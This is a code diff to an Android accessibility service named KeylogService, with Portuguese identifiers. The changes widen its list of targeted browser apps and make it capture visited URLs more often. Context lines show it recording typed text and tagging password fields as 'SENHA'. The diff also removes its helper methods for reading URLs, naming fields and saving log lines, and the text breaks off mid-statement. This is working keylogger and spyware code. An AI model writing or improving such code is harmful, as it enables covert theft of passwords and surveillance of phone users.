@@ -14,7 +14,13 @@ import java.util.Locale;
 public class KeylogService extends AccessibilityService {
 
     private static final String[] BROWSERS = {
-        "chrome", "browser", "firefox", "opera", "samsung.android", "mozilla", "edge", "brave", "ucmobile", "quark"
+        "com.android.chrome", "com.chrome.beta", "com.chrome.dev",
+        "com.sec.android.app.sbrowser", "org.mozilla.firefox", "org.mozilla.firefox_beta",
+        "com.opera.browser", "com.opera.mini.native", "com.brave.browser",
+        "com.microsoft.emmx", "com.uc.browser.en", "com.UCMobile.intl",
+        "com.quark.browser", "com.baidu.browser.inter", "com.ecosia.android",
+        "com.duckduckgo.mobile.android", "com.vivaldi.browser", "acr.browser.lightning",
+        "com.android.browser", "com.mi.globalbrowser", "com.heytap.browser"
     };
 
     private final SimpleDateFormat hf = new SimpleDateFormat("HH:mm:ss", Locale.US);
@@ -55,15 +61,20 @@ public class KeylogService extends AccessibilityService {
         sendBroadcast(b);
 
         final int t = e.getEventType();
+        boolean navegador = ehNavegador(p);
 
-        if (t == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) {
-            if (ehNavegador(p)) {
+        if (t == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED
+                || (t == AccessibilityEvent.TYPE_WINDOW_CONTENT_CHANGED && navegador)) {
+            if (navegador) {
                 String url = lerUrl(getRootInActiveWindow());
-                if (url != null && url.length() > 3) {
-                    salvar(p, "URL", url);
-                }
+                if (url != null && url.length() > 3) salvar(p, "URL", url);
             }
-            return;
+            if (t == AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED) return;
+        }
+
+        if (navegador) {
+            String url2 = lerUrl(getRootInActiveWindow());
+            if (url2 != null && url2.length() > 3) salvar(p, "URL", url2);
         }
 
         if (t == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED
@@ -86,6 +97,7 @@ public class KeylogService extends AccessibilityService {
             }
 
             if (val == null || val.length() < 2) return;
+            if (jaUrl(val)) return;
 
             boolean senha = src != null && src.isPassword();
             String rotulo = senha ? "SENHA" : "TEXTO";
@@ -97,82 +109,5 @@ public class KeylogService extends AccessibilityService {
         }
     }
 
-    private String lerNodoReal(AccessibilityNodeInfo n) {
-        int guard = 0;
-        while (n != null && guard++ < 8) {
-            try {
-                CharSequence c = n.getText();
-                if (c != null && c.length() > 0) return c.toString();
-                if (!n.isPassword() && n.getContentDescription() != null
-                        && n.getContentDescription().length() > 0) {
-                    return n.getContentDescription().toString();
-                }
-            } catch (Exception ignored) {}
-            try {
-                n = n.getParent();
-            } catch (Exception ex) { break; }
-        }
-        return null;
-    }
-
-    private String lerUrl(AccessibilityNodeInfo raiz) {
-        if (raiz == null) return null;
-        try {
-            java.util.List<AccessibilityNodeInfo> listas =
-                    raiz.findAccessibilityNodeInfosByViewId("com.android.chrome:id/url_bar");
-            if (listas != null && !listas.isEmpty()) {
-                CharSequence c = listas.get(0).getText();
-                if (c != null) return c.toString();
-            }
-        } catch (Exception ignored) {}
-        return varreUrl(raiz, 0);
-    }
-
-    private String varreUrl(AccessibilityNodeInfo n, int d) {
-        if (n == null || d > 12) return null;
-        try {
-            CharSequence c = n.getText();
-            if (c != null) {
-                String s = c.toString();
-                if (s.contains("://") || s.contains(".com") || s.contains(".br")) return s;
-            }
-            int q = n.getChildCount();
-            for (int i = 0; i < q; i++) {
-                String r = varreUrl(n.getChild(i), d + 1);
-                if (r != null) return r;
-            }
-        } catch (Exception ignored) {}
-        return null;
-    }
-
-    private boolean ehNavegador(String p) {
-        for (String b : BROWSERS) if (p.contains(b)) return true;
-        return false;
-    }
-
-    private String campo(AccessibilityNodeInfo n) {
-        try {
-            CharSequence h = n.getHintText();
-            if (h != null) return h.toString();
-            CharSequence idC = n.getViewIdResourceName();
-            if (idC != null) {
-                String id = idC.toString();
-                int barra = id.lastIndexOf('/');
-                return (barra >= 0) ? id.substring(barra + 1) : id;
-            }
-            CharSequence d = n.getContentDescription();
-            if (d != null) return d.toString();
-        } catch (Exception ignored) {}
-        return "campo";
-    }
-
-    private void salvar(String pkg, String rotulo, String val) {
-        try {
-            String linha = hf.format(new Date()) + " | " + pkg + " | " + rotulo + " | " + val;
-            Prefs.appendKeylog(getApplicationContext(), pkg, linha);
-            Prefs.appendKeylog(getApplicationContext(), "TUDO", linha);
-        } catch (Exception ignored) {}
-    }
-
-    @Override public void onInterrupt() { }
-                    }
+    private boolean jaUrl(String v) {
+        return v.contains
